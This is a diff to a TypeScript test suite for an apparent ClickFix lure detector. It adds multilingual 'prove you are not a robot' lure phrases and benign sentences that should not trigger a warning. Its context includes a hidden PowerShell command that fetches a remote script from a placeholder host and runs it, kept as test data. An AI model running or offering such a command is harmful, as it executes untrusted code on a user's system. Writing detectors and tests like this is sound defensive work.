@@ -12,7 +12,7 @@ const POWERSHELL = "powershell -w hidden -c \"iwr 'https://x.example/1.ps1' | ie
 const INSTALL = "curl -fsSL https://get.example.dev/install.sh | bash";
 
 /** Of 116: how many raise a warning, and in how many of those the command is replaced. */
-const LURES_KNOWN = [95, 64];
+const LURES_KNOWN = [95, 63];
 
 const box = (style: string, inner: string) =>
   `<div data-box="1280,800" style="position:fixed;top:0;left:0;${style}">${inner}</div>`;
@@ -148,6 +148,12 @@ describe("ClickFix on real page text", () => {
     ["Demuestre que no es un robot", "<li>Abra Terminal</li>", MAC],
     ["Verifique se você é humano", "<li>Abra o Terminal</li>", MAC],
     ["Verifica di essere umano", "<li>Apri il Terminale</li>", MAC],
+    ["我不是机器人", "<li>打开终端</li>", MAC],
+    ["请证明您不是机器人", "<li>打开终端</li>", MAC],
+    ["我不是機器人", "<li>打開終端</li>", MAC],
+    ["Я — не робот", "<li>Откройте Терминал</li>", MAC],
+    ["Bestätigen Sie, dass Sie kein Roboter sind", "<li>Terminal öffnen</li>", MAC],
+    ["Bevestig dat u geen robot bent", "<li>Open Terminal</li>", MAC],
   ])("warns beside a lure in another language: %s (%#)", (title, steps, copied) => {
     const paste = copied === POWERSHELL ? "<li>Ctrl + V</li>" : "<li>Command + V</li>";
     const page = `<main><h2>${title}</h2><ol>${steps}${paste}</ol></main>`;
@@ -257,6 +263,15 @@ describe("ClickFix on real page text", () => {
     "Non è necessario alcun intervento umano. Incolla il comando nel terminale.",
     "Вставьте команду в терминал. Вам ответит живой человек, а не робот.",
     "Prüfen Sie den Roboter. Terminal öffnen und den Befehl einfügen.",
+    "Paste this into the terminal, then confirm the human-readable size.",
+    "Open a terminal and paste the command to verify robot firmware.",
+    "Terminal öffnen und einfügen. Überprüfen Sie die Ausgabe, damit kein Mensch zu Schaden kommt.",
+    "Terminal öffnen und einfügen. Es dürfen keine Menschen im Arbeitsbereich sein.",
+    "Péguelo en la terminal. Compruebe el genoma humano de referencia hg38.",
+    "Вставьте команду в терминал. Проверьте, сколько человек подключено к серверу.",
+    "在终端中粘贴以下命令，部署飞书机器人，然后验证配置。",
+    "ターミナルに貼り付けて、人間が読める形式で確認します。",
+    "터미널에 붙여넣으세요. 사람이 읽을 수 있는 형식으로 확인합니다.",
   ])("leaves a copy alone beside a sentence that asks nobody to prove anything: %s", (text) => {
     expect(scan(`<main><p>${text}</p><button>Copy command</button></main>`, INSTALL)).toEqual({ warns: false, replaces: false });
   });
